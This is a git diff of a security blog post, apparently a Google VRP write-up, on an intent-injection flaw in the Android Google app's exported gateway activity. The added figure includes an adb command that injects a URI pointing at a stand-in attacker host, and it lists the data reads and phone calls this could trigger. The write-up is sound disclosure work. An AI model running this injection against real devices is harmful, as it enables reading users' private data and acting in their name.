@@ -4,6 +4,8 @@ date: "2026-05-29"
 category: "Security"
 tags: ["Google VRP", "Android", "Intent Injection", "Mobile Security", "Bug Bounty", "DEX Analysis"]
 readingTime: "14 min read"
+platform: "Google VRP"
+severity: "Intent injection"
 summary: "A systematic security analysis of AGSA's intent routing matrix combining static DEX bytecode analysis with ADB-based dynamic testing — uncovering a Velour inner-intent injection primitive that allows attacker-controlled URIs to be stamped onto internal dispatch intents through the exported GoogleAppGatewayActivity."
 ---
 
@@ -102,7 +104,51 @@ If any Velour module handler calls `startActivity()` on this inner intent — an
 - **`content://` URI**: Reads content providers with AGSA's permission set — Gmail, Drive, Photos.
 - **`tel://` URI**: Places phone calls through the dialer with zero user interaction gates.
 
-This is the classical Confused Deputy problem [1] meta-morphosed into Android's intent routing layer. The gateway (deputy) has permission to route into the Velour dynamic module system (privileged operation). The attacker (confused principal) tricks the deputy into stamping an attacker-supplied URI onto an intent that the deputy then forwards to a module handler. If that handler trusts the inner intent's data field — and why would not it? it came from the deputy — the attacker achieves arbitrary URI launch within AGSA's identity.
+This is the classical Confused Deputy problem [1] meta-morphosed into Android's intent routing layer. The gateway (deputy) has permission to route into the Velour dynamic module system (privileged operation). The attacker (confused principal) tricks the deputy into stamping an attacker-supplied URI onto an intent that the deputy then forwards to a module handler. If that handler trusts the inner intent's data field - and why would not it? it came from the deputy - the attacker achieves arbitrary URI launch within AGSA's identity.
+
+<div class="fig" data-tabs-root>
+<div class="fig-head">
+<span class="fig-head-title"><span class="nf nf-md-call_split" aria-hidden="true"></span> Velour inner-intent routing &middot; the confused deputy</span>
+<span class="fig-head-meta">dynact:// &rarr; eqli.a(Intent) &rarr; inner Intent</span>
+</div>
+<div class="fig-controls" role="tablist" aria-label="Injection view">
+<button type="button" class="fig-btn" role="tab" data-tab="chain" aria-selected="true">01 &middot; Injection chain</button>
+<button type="button" class="fig-btn" role="tab" data-tab="impact" aria-selected="false">02 &middot; URI scheme consequences</button>
+</div>
+<div class="fig-body">
+<div class="fig-panel" data-panel="chain">
+<div class="ds-row">
+<div class="ds-node is-bad"><strong>Attacker app</strong><small>Zero permissions. Sends an explicit intent to the exported gateway.</small></div>
+<span class="ds-arrow">&rarr;</span>
+<div class="ds-node is-accent"><strong>GoogleAppGatewayActivity</strong><small>Exported &middot; android:permission="null" &middot; accepts dynact://</small></div>
+<span class="ds-arrow">&rarr;</span>
+<div class="ds-node"><strong>Velour host</strong><small>VelvetDynamicHostActivity is NOT exported &mdash; reachable only through the gateway.</small></div>
+</div>
+<div class="ds-arrow-down">&darr;</div>
+<div class="ds-row">
+<div class="ds-node"><strong>eqli.a(Intent)</strong><small>Reads query parameter <span class="ds-pill accent">data</span> from the incoming URI.</small></div>
+<span class="ds-arrow">&rarr;</span>
+<div class="ds-node is-bad"><strong>Uri.parse(data)</strong><small>Attacker-controlled URI treated as trusted configuration.</small></div>
+<span class="ds-arrow">&rarr;</span>
+<div class="ds-node is-warn"><strong>Inner Intent</strong><small>Fresh Intent with the attacker&rsquo;s data URI stamped on it, forwarded to the loaded module handler.</small></div>
+</div>
+<div class="ds-divider"></div>
+<pre class="ds-code">adb shell am start \
+  -d "dynact://legacy/velour/IntentRouterActivity?data=<span class="hl">http://attacker.com/payload</span>" \
+  -n "com.google.android.googlequicksearchbox/...GoogleAppGatewayActivity"</pre>
+</div>
+<div class="fig-panel" data-panel="impact" hidden>
+<div class="ds-grid-2">
+<div class="ds-node is-warn"><strong>http:// &middot; https://</strong><small>Opens inside AGSA&rsquo;s Custom Tab or internal WebView. Five WebViews in scope expose JavaScript bridges.</small></div>
+<div class="ds-node is-bad"><strong>content://</strong><small>Reads content providers with AGSA&rsquo;s permission set &mdash; Gmail, Drive, Photos.</small></div>
+<div class="ds-node is-bad"><strong>intent://</strong><small>Launches arbitrary AGSA-internal activities: confused deputy, personified.</small></div>
+<div class="ds-node is-warn"><strong>tel://</strong><small>Places phone calls through the dialer with zero user-interaction gates.</small></div>
+</div>
+<div class="ds-note" style="margin-top:0.9rem"><strong>Confirmed primitive, probabilistic execution.</strong> The data parameter is parsed and stamped onto the inner Intent deterministically. Velour handlers load dynamically at runtime, so the post-dispatch startActivity() call could not be instrumented on Knox.</div>
+</div>
+</div>
+<div class="fig-foot">Static analysis: eqli.java inner-intent extraction &middot; Dynamic: ADB intent dispatch traces.</div>
+</div>
 
 ---
 
